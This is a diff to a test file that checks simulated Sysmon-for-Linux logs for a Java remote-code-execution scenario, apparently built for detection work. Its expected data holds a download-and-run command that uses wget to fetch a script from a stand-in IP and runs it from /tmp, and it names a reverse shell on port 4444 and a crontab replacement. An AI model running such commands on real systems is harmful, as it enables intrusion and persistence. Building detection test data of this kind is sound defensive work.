@@ -95,6 +95,30 @@ describe('the journal of app-01', () => {
     }
   });
 
+  it('writes of a parent what Sysmon does: one word, or nothing when it did not see it start', () => {
+    // As recorded on Ubuntu 24.04 (S15b): cron and sshd fork for each job and session, and
+    // systemd was there before.
+    const starts = sysmon
+      .map(({ entry }) => entry.MESSAGE ?? '')
+      .filter((xml) => eventId(xml) === 1)
+      .map(sysmonData);
+    const guids = new Set(starts.map((p) => p.ProcessGuid));
+    const parents = (known: boolean) =>
+      starts.filter((p) => (p.ParentImage !== '-') === known && p.CommandLine !== 'id');
+    expect(new Set(parents(true).map((p) => p.ParentCommandLine))).toEqual(
+      new Set(['/bin/sh', '/bin/bash', '-bash', 'sudo', 'sh', 'bash']),
+    );
+    for (const p of parents(true)) expect(guids).toContain(p.ParentProcessGuid);
+    const unknown = parents(false);
+    expect(new Set(unknown.map((p) => (p.CommandLine ?? '').split(' ')[0]))).toEqual(
+      new Set(['/bin/sh', '-bash', '/usr/bin/java']),
+    );
+    for (const p of unknown) {
+      expect(p.ParentProcessGuid).toMatch(/^\{[0-]+\}$/);
+      expect(p).toMatchObject({ ParentCommandLine: '-', ParentUser: '-' });
+    }
+  });
+
   it('keeps the background away from what the Linux rules look for', () => {
     const background = sysmon.filter(({ line }) => line.scenario === null);
     expect(background.length).toBeGreaterThan(1_500);
@@ -133,18 +157,21 @@ describe('the java-app-rce scenario', () => {
     );
     expect(fromJvm.map((p) => p.CommandLine)).toEqual([
       '/bin/sh -c id',
-      'id',
       '/bin/sh -c /usr/bin/wget -q -O /tmp/.inv-cache http://203.0.113.120/k.sh; sh /tmp/.inv-cache',
-      'sh /tmp/.inv-cache',
     ]);
     for (const p of fromJvm) {
       expect(p).toMatchObject({ ParentImage: '-', ParentCommandLine: '-', ParentUser: '-' });
       // A thread id of the JVM, which is not the JVM's process id.
       expect(Number(p.ParentProcessId)).toBeGreaterThan(2214);
     }
-    // What the script and the reverse shell start has a parent Sysmon knows.
-    const whoami = processes.find((p) => p.Image === '/usr/bin/whoami');
-    expect(whoami).toMatchObject({ ParentImage: '/usr/bin/bash', ParentCommandLine: 'bash -i' });
+    // What those shells, the script and the reverse shell start has a parent Sysmon knows.
+    const parentOf = (commandLine: string) => {
+      const child = processes.find((p) => p.CommandLine === commandLine);
+      return [child?.ParentImage, child?.ParentCommandLine];
+    };
+    expect(parentOf('id')).toEqual(['/usr/bin/dash', '/bin/sh']);
+    expect(parentOf('sh /tmp/.inv-cache')).toEqual(['/usr/bin/dash', '/bin/sh']);
+    expect(parentOf('whoami')).toEqual(['/usr/bin/bash', 'bash']);
   });
 
   it('opens the reverse shell to port 4444 and replaces the crontab', () => {
